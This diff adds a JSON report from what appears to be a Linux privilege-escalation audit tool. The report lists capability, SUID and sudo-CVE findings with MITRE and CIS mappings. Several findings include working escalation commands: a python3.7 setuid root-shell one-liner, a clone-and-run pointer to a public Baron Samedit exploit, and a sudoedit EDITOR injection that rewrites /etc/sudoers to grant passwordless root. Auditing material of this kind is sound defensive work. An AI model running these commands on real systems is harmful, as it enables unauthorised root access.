@@ -1,0 +1,174 @@
+{
+  "os": "linux",
+  "total": 8,
+  "findings": [
+    {
+      "type": "capabilities",
+      "severity": "CRITICAL",
+      "binary": "python3.7",
+      "full_path": "/usr/bin/python3.7",
+      "caps": "cap_setuid+ep",
+      "commands": [
+        "/usr/bin/python3.7 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'"
+      ],
+      "primary_command": [
+        "/usr/bin/python3.7 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'"
+      ],
+      "other_commands": [],
+      "certainty": "certain",
+      "effect": "set UID of the process (root shell if the binary can execute code)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "capabilities",
+      "severity": "HIGH",
+      "binary": "ping",
+      "full_path": "/usr/bin/ping",
+      "caps": "cap_net_raw+ep",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "conditional",
+      "effect": "open raw sockets (packet sniffing; low direct privesc value)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo_cve",
+      "severity": "CRITICAL",
+      "cve": "CVE-2021-3156",
+      "name": "Baron Samedit",
+      "commands": [
+        "# CVE-2021-3156 Baron Samedit — installed sudo 1.8.31 is in the vulnerable range",
+        "sudoedit -s Y",
+        "# password prompt = vulnerable; help text = patched",
+        "# PoC: git clone https://github.com/blasty/CVE-2021-3156 && cd CVE-2021-3156 && make && ./exploit",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "primary_command": [
+        "sudoedit -s Y"
+      ],
+      "other_commands": [
+        "# CVE-2021-3156 Baron Samedit — installed sudo 1.8.31 is in the vulnerable range",
+        "# password prompt = vulnerable; help text = patched",
+        "# PoC: git clone https://github.com/blasty/CVE-2021-3156 && cd CVE-2021-3156 && make && ./exploit",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "certainty": "needs-check",
+      "verify": "sudoedit -s Y",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo_cve",
+      "severity": "CRITICAL",
+      "cve": "CVE-2023-22809",
+      "name": "sudoedit EDITOR args injection",
+      "commands": [
+        "# CVE-2023-22809 sudoedit EDITOR args injection — installed sudo 1.8.31 is in the vulnerable range",
+        "sudo --version",
+        "# needs a sudoedit rule for a file you can edit, e.g.: sudoedit /etc/hosts",
+        "EDITOR='vim -- /etc/sudoers' sudoedit /etc/hosts",
+        "# in vim: :wq overwrites /etc/sudoers — add: ALL ALL=(ALL) NOPASSWD: ALL",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "primary_command": [
+        "sudo --version",
+        "EDITOR='vim -- /etc/sudoers' sudoedit /etc/hosts"
+      ],
+      "other_commands": [
+        "# CVE-2023-22809 sudoedit EDITOR args injection — installed sudo 1.8.31 is in the vulnerable range",
+        "# needs a sudoedit rule for a file you can edit, e.g.: sudoedit /etc/hosts",
+        "# in vim: :wq overwrites /etc/sudoers — add: ALL ALL=(ALL) NOPASSWD: ALL",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "certainty": "needs-check",
+      "verify": "sudo --version",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "su",
+      "full_path": "/bin/su",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "umount",
+      "full_path": "/bin/umount",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "passwd",
+      "full_path": "/usr/bin/passwd",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "newgrp",
+      "full_path": "/usr/bin/newgrp",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 5,
+    "modules_total": 30,
+    "modules_matched": 12,
+    "modules_without_section": [
+      "doas",
+      "writable_passwd",
+      "shadow_readable",
+      "path_hijack",
+      "groups",
+      "nfs",
+      "systemd_service",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "motd_writable",
+      "lxd_group",
+      "docker_group",
+      "tmux_socket",
+      "service_binary",
+      "ssh_keys",
+      "writable_exec_script"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
